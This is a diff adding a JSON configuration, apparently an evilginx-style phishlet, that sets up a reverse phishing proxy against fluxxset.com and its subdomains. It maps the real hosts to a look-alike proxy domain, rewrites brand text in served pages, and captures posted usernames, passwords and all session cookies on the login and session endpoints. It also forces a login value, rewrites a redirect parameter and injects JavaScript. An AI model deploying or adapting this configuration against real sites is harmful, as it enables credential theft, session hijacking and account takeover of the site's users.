@@ -1,0 +1,133 @@
+
+{
+  "name": "fluxxset.com",
+  "author": "@fluxxset",
+  "min_version": "1.0.0",
+  "target_url": "https://fluxxset.com/",
+  "redirect_url": "https://fluxxset.com/",
+  "proxy_domain": "xx.in",
+  "proxy_auth": "/xxx/ekfbsejhbesjhfgive",
+  "hosts_to_proxy": [
+    {
+      "host": "fluxxset.com",
+      "orignal_subdomain": "",
+      "proxy_subdomain": "",
+      "reverce_filter": true,
+      "auto_filter": true
+    },
+    {
+      "host": "www.fluxxset.com",
+      "orignal_subdomain": "www",
+      "proxy_subdomain": "www",
+      "reverce_filter": true,
+      "auto_filter": true
+    },
+    {
+      "host": "fourthwall.fluxxset.com",
+      "orignal_subdomain": "fourthwall",
+      "proxy_subdomain": "fourthwall",
+      "reverce_filter": true,
+      "auto_filter": true
+    },
+    {
+      "host": "hire.fluxxset.com",
+      "orignal_subdomain": "hire",
+      "proxy_subdomain": "hire",
+      "reverce_filter": true,
+      "auto_filter": true
+    },
+    {
+      "host": "shop.fluxxset.com",
+      "orignal_subdomain": "shop",
+      "proxy_subdomain": "shop",
+      "reverce_filter": true,
+      "auto_filter": true
+    },
+    {
+      "host": "tools.fluxxset.com",
+      "orignal_subdomain": "tools",
+      "proxy_subdomain": "tools",
+      "reverce_filter": true,
+      "auto_filter": true
+    },
+    {
+      "host": "www.fourthwall.fluxxset.com",
+      "orignal_subdomain": "www.fourthwall",
+      "proxy_subdomain": "wxxxxwall",
+      "reverce_filter": true,
+      "auto_filter": true
+    }
+  ],
+  "filters": [
+    {
+      "type": "url",
+      "url": "*",
+      "method": "GET",
+      "locate": "Fluxxset",
+      "replace": "Changed"
+    },
+    {
+      "type": "url",
+      "url": "*",
+      "method": "GET",
+      "locate": "fluxxset.com",
+      "replace": "xx.in"
+    }
+  ],
+  "auth_urls": [
+    "/login",
+    "/session"
+  ],
+  "credentials": [
+    {
+      "type": "post",
+      "name": "username",
+      "keyword": "login",
+      "regexp": "false"
+    },
+    {
+      "type": "post",
+      "name": "password",
+      "keyword": "password",
+      "regexp": "false"
+    }
+  ],
+  "cookies": [
+    "*"
+  ],
+  "force_post": [
+    {
+      "url": "/session",
+      "method": "POST",
+      "keyword": "login",
+      "regexp": "false",
+      "replace_value": "admin"
+    }
+  ],
+  "force_get": [
+    {
+      "url": "/login",
+      "method": "GET",
+      "keyword": "redirect_url",
+      "regexp": "false",
+      "replace_value": "/t/evilginx-redirect-loop/1722"
+    }
+  ],
+  "inject_js": [
+    {
+      "host": "fluxxset.com",
+      "url": "/",
+      "js_code": "console.log('Hello, world!');"
+    }
+  ],
+  "landing_url": "/login",
+  "landing_host": "fluxxset.com",
+
+  "redirect_on_host": "fluxxset.com",
+  "redirect_on_url": "/home",
+  "redirect_on_param": {
+    "param": "next",
+    "value": "/xytz"
+  },
+  "after_login_url": "https://fluxxset.com/xytz"
+}
